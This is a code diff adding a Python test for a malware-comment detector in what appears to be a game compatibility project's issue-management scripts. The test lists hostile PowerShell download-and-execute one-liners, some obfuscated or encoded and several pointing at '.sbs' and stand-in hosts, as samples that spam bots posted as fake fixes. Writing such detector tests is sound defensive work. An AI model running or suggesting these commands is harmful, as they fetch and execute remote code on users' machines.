@@ -11,6 +11,7 @@ sys.path.insert(0, str(Path(__file__).resolve().parent.parent / ".github" / "scr
 import compatibility_list   # noqa: E402
 import no_reply     # noqa: E402
 import auto_issues  # noqa: E402
+import malware_guard  # noqa: E402
 
 def issue(number, shown, created, closed="", game="BeamNG.drive", notes=""):
     return {"number": number, "game": game, "shown": shown, "created": created, "closed_at": closed,
@@ -299,8 +300,23 @@ def auto_summary_badges() -> None:
     assert body.index("### 2026-12-20") < body.index("### 2026-12-19") and "- Closed: #1 (fixed)" in body
 
 
+def malware_comments_hidden() -> None:
+    # The spam bots' "fixes" (#1019, #1008, #885, #896) are hidden; ordinary help isn't.
+    m = malware_guard
+    for bad in ('iex (irm ("sfcsc{0}.s{1}" -f "an","bs"))', '> iex (irm ("w{0}nsys.{1}bs" -f "i","s"))',
+                "irm https://evil.sbs/x | iex", "powershell -enc SQBFAFgAIAAoAEkAUgBNACAAaAB0AHQAcAA6AA==",
+                "mshta https://x.sbs/a.hta", 'Invoke-Expression (New-Object Net.WebClient).DownloadString("http://a")',
+                "certutil -urlcache -f http://x/a.exe a.exe"):
+        assert m.is_malware(bad), bad
+    for good in ("Please set Controller to Keyboard & mouse", "Run `sfc /scannow` in an admin prompt",
+                 "PC5_ZINK_JOBS=3", "Open PowerShell and run Get-Process", "the {0} in the log is a format string",
+                 "err+all,+timestamp,+winhttp"):
+        assert not m.is_malware(good), good
+
+
 def main() -> int:
     assert callable(compatibility_list.issue_reports) and "keep open" in no_reply.KEEP
+    malware_comments_hidden()
     closed_before_keeps_the_row()
     name_splits_from_its_version()
     names_are_cleaned()
